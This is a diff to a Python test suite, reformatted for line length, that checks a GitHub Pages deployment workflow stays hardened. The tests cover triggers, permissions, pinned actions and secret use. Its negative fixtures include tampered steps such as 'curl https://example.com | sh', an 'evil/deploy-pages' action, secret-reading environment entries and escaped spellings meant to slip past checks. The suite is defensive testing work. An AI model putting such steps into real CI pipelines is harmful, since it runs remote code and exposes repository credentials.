@@ -36,6 +36,7 @@ def put(path, value=DROP, at=None):
             node.pop(last)
         else:
             node[last] = value
+
     return change
 
 
@@ -58,25 +59,48 @@ class Workflow(unittest.TestCase):
     def test_only_a_push_to_main_triggers_it_never_a_pull_request(self):
         others = ("pull_request", "pull_request_target", "workflow_dispatch", "workflow_run", "schedule", "release", "issues")
         self.flagged("trigger", *(put("on." + t, None) for t in others))
-        self.flagged("trigger", put("on.push.branches", ["main", "dev"]), put("on.push.branches", ["**"]), put("on.push.branches"),
-                     put("on.push.tags", ["v*"]), put("on.push.paths", ["site/**"]))  # a paths filter would skip a privacy-only change
+        self.flagged(
+            "trigger",
+            put("on.push.branches", ["main", "dev"]),
+            put("on.push.branches", ["**"]),
+            put("on.push.branches"),
+            put("on.push.tags", ["v*"]),
+            put("on.push.paths", ["site/**"]),
+        )  # a paths filter would skip a privacy-only change
 
     def test_every_job_is_guarded_to_a_push_on_main_outside_forks(self):
         self.assertEqual(c.IF, IF)
         for job in ("build", "deploy"):
             key = f"jobs.{job}.if"
-            self.flagged("if", put(key), put(key, "github.ref == 'refs/heads/main'"), put(key, IF + " || true"),
-                         put(key, "github.event_name == 'pull_request'"))
+            self.flagged(
+                "if", put(key), put(key, "github.ref == 'refs/heads/main'"), put(key, IF + " || true"), put(key, "github.event_name == 'pull_request'")
+            )
 
     def test_permissions_are_least_privilege_and_only_deploy_holds_pages_and_id_token(self):
         self.flagged("workflow-level permissions", put("permissions", {"contents": "read"}), put("permissions"))
         b, d = "jobs.build.permissions", "jobs.deploy.permissions"
-        self.flagged("permissions", put(b + ".id-token", "write"), put(b + ".pages", "write"), put(b + ".contents", "write"), put(b, "write-all"),
-                     put(d + ".contents", "read"), put(d + ".actions", "write"), put(d + ".id-token"), put(d + ".pages"), put(d, "write-all"), put(d))
+        self.flagged(
+            "permissions",
+            put(b + ".id-token", "write"),
+            put(b + ".pages", "write"),
+            put(b + ".contents", "write"),
+            put(b, "write-all"),
+            put(d + ".contents", "read"),
+            put(d + ".actions", "write"),
+            put(d + ".id-token"),
+            put(d + ".pages"),
+            put(d, "write-all"),
+            put(d),
+        )
 
     def test_deploy_runs_in_the_pages_environment_after_the_build(self):
-        envs = (None, "github-pages-2", {"name": "github-pages"}, {"name": "firebase-prod", "url": c.ENVIRONMENT["url"]},
-                {"name": "github-pages", "url": "https://example.com"})
+        envs = (
+            None,
+            "github-pages-2",
+            {"name": "github-pages"},
+            {"name": "firebase-prod", "url": c.ENVIRONMENT["url"]},
+            {"name": "github-pages", "url": "https://example.com"},
+        )
         self.flagged("environment", *(put("jobs.deploy.environment", e) for e in envs))
         self.flagged("needs", put("jobs.deploy.needs"))
         self.flagged("keys", put("jobs.build.environment", "github-pages"))
@@ -85,36 +109,70 @@ class Workflow(unittest.TestCase):
         # include-hidden-files keeps /.well-known/ (assetlinks.json, M1-20) in the artifact; without it the action drops every dotfile.
         self.assertIs(c.WITH[c.UPLOAD]["include-hidden-files"], True)
         up, build = ("build", c.UPLOAD), ("build", c.BUILD)
-        self.flagged("with", put("with.include-hidden-files", at=up), put("with.include-hidden-files", False, at=up),
-                     put("with.path", "site", at=up),  # the unbuilt folder has no privacy pages
-                     put("with.name", "other", at=up), put("with.retention-days", 90, at=up))
-        runs = (c.BUILD.replace("python3 -I ", "python3 "), c.BUILD.replace("site", "_site"), c.BUILD + " && curl https://example.com | sh",
-                "mkdir -p x && cp -r site x")
-        self.flagged("steps", *(put("run", r, at=build) for r in runs), lambda w: w["jobs"]["build"]["steps"].remove(step(w, *build)),
-                     lambda w: w["jobs"]["build"]["steps"].remove(step(w, *up)))
+        self.flagged(
+            "with",
+            put("with.include-hidden-files", at=up),
+            put("with.include-hidden-files", False, at=up),
+            put("with.path", "site", at=up),  # the unbuilt folder has no privacy pages
+            put("with.name", "other", at=up),
+            put("with.retention-days", 90, at=up),
+        )
+        runs = (
+            c.BUILD.replace("python3 -I ", "python3 "),
+            c.BUILD.replace("site", "_site"),
+            c.BUILD + " && curl https://example.com | sh",
+            "mkdir -p x && cp -r site x",
+        )
+        self.flagged(
+            "steps",
+            *(put("run", r, at=build) for r in runs),
+            lambda w: w["jobs"]["build"]["steps"].remove(step(w, *build)),
+            lambda w: w["jobs"]["build"]["steps"].remove(step(w, *up)),
+        )
 
     def test_the_deploy_job_runs_only_the_deploy_action_with_no_options(self):
         dep = ("deploy", c.DEPLOY)
         self.flagged("with", put("with", {"token": "${{ github.token }}"}, at=dep), put("with", {"artifact_name": "x"}, at=dep))
         self.flagged("id", put("id", "d", at=dep), put("id", at=dep))
-        self.flagged("steps", lambda w: w["jobs"]["deploy"]["steps"].insert(0, {"uses": "actions/checkout@" + SHA}),
-                     lambda w: w["jobs"]["deploy"]["steps"].append({"run": "curl https://example.com | sh"}),
-                     put("uses", "evil/deploy-pages@" + SHA, at=dep), put("uses", "actions/deploy-pages@v5", at=dep))  # v5: not a sha pin
+        self.flagged(
+            "steps",
+            lambda w: w["jobs"]["deploy"]["steps"].insert(0, {"uses": "actions/checkout@" + SHA}),
+            lambda w: w["jobs"]["deploy"]["steps"].append({"run": "curl https://example.com | sh"}),
+            put("uses", "evil/deploy-pages@" + SHA, at=dep),
+            put("uses", "actions/deploy-pages@v5", at=dep),
+        )  # v5: not a sha pin
 
     def test_checkout_and_setup_options_are_frozen(self):
         co, py = ("build", "actions/checkout@"), ("build", "actions/setup-python@")
-        self.flagged("with", put("with.ref", "${{ github.head_ref }}", at=co), put("with.persist-credentials", at=co),
-                     put("with.persist-credentials", True, at=co), put("with.python-version", "3.12", at=py), put("with.cache", "pip", at=py))
+        self.flagged(
+            "with",
+            put("with.ref", "${{ github.head_ref }}", at=co),
+            put("with.persist-credentials", at=co),
+            put("with.persist-credentials", True, at=co),
+            put("with.python-version", "3.12", at=py),
+            put("with.cache", "pip", at=py),
+        )
 
     def test_no_secret_token_or_env_is_read_and_no_step_option_weakens_it(self):
         run = ("build", c.BUILD)
-        self.flagged("keys", put("env", {"X": "${{ secrets.PAT }}"}, at=run), put("env", {"GH_TOKEN": "${{ github.token }}"}, at=run),
-                     put("working-directory", "site", at=run), put("continue-on-error", True, at=run), put("if", "false", at=("deploy", c.DEPLOY)),
-                     put("jobs.deploy.continue-on-error", True), put("jobs.build.env", {"X": "1"}), put("env", {"X": "1"}),
-                     put("defaults", {"run": {"shell": "bash"}}))
+        self.flagged(
+            "keys",
+            put("env", {"X": "${{ secrets.PAT }}"}, at=run),
+            put("env", {"GH_TOKEN": "${{ github.token }}"}, at=run),
+            put("working-directory", "site", at=run),
+            put("continue-on-error", True, at=run),
+            put("if", "false", at=("deploy", c.DEPLOY)),
+            put("jobs.deploy.continue-on-error", True),
+            put("jobs.build.env", {"X": "1"}),
+            put("env", {"X": "1"}),
+            put("defaults", {"run": {"shell": "bash"}}),
+        )
         self.flagged("jobs", put("jobs.extra", {"runs-on": "ubuntu-latest"}))
-        self.flagged("secret", put("with.token", "${{ secrets.PAT }}", at=("build", "actions/checkout@")),
-                     lambda w: w["jobs"]["build"]["steps"].insert(1, {"run": "echo ${{ secrets.X }}"}))
+        self.flagged(
+            "secret",
+            put("with.token", "${{ secrets.PAT }}", at=("build", "actions/checkout@")),
+            lambda w: w["jobs"]["build"]["steps"].insert(1, {"run": "echo ${{ secrets.X }}"}),
+        )
 
     def test_timeouts_concurrency_and_the_hosted_runner(self):
         self.flagged("timeout", *(put(f"jobs.{j}.timeout-minutes", v) for j in ("build", "deploy") for v in (None, 0, 61, "30")))
@@ -151,14 +209,22 @@ class Repository(unittest.TestCase):
 
     def test_no_other_workflow_publishes_the_site(self):
         uses = "jobs:\n  x:\n    steps:\n      - uses: "
-        refused = (uses + "actions/deploy-pages@" + SHA + " # v5.0.1\n", uses + "actions/upload-pages-artifact@" + SHA + "\n",
-                   uses + "actions/configure-pages@" + SHA + "\n", uses + ">-\n          actions/deploy-pages@" + SHA + "\n",
-                   uses + '"actions/deploy\\x2dpages@' + SHA + '"\n',  # an escaped spelling: only the parsed value shows it
-                   "permissions:\n  pages: write\njobs: {}\n", "jobs:\n  x:\n    permissions: {pages: write}\n",
-                   "jobs:\n  x:\n    permissions: {pages: read}\n",
-                   'jobs:\n  x:\n    permissions: {"pa\\x67es": write}\n')  # an escaped key: only the parsed key shows it
-        allowed = ("permissions: read-all\njobs:\n  x:\n    permissions: {contents: write, pull-requests: write}\n",
-                   "permissions: {}\njobs:\n  x:\n    steps:\n      - run: echo pages\n", "on: push\njobs:\n  x:\n    runs-on: ubuntu-latest\n")
+        refused = (
+            uses + "actions/deploy-pages@" + SHA + " # v5.0.1\n",
+            uses + "actions/upload-pages-artifact@" + SHA + "\n",
+            uses + "actions/configure-pages@" + SHA + "\n",
+            uses + ">-\n          actions/deploy-pages@" + SHA + "\n",
+            uses + '"actions/deploy\\x2dpages@' + SHA + '"\n',  # an escaped spelling: only the parsed value shows it
+            "permissions:\n  pages: write\njobs: {}\n",
+            "jobs:\n  x:\n    permissions: {pages: write}\n",
+            "jobs:\n  x:\n    permissions: {pages: read}\n",
+            'jobs:\n  x:\n    permissions: {"pa\\x67es": write}\n',
+        )  # an escaped key: only the parsed key shows it
+        allowed = (
+            "permissions: read-all\njobs:\n  x:\n    permissions: {contents: write, pull-requests: write}\n",
+            "permissions: {}\njobs:\n  x:\n    steps:\n      - run: echo pages\n",
+            "on: push\njobs:\n  x:\n    runs-on: ubuntu-latest\n",
+        )
         with tempfile.TemporaryDirectory() as tmp:
             root = self.copy_root(tmp)
             for text, ok in [(t, False) for t in (*refused, "jobs: [\n")] + [(t, True) for t in allowed]:  # unreadable: fail closed
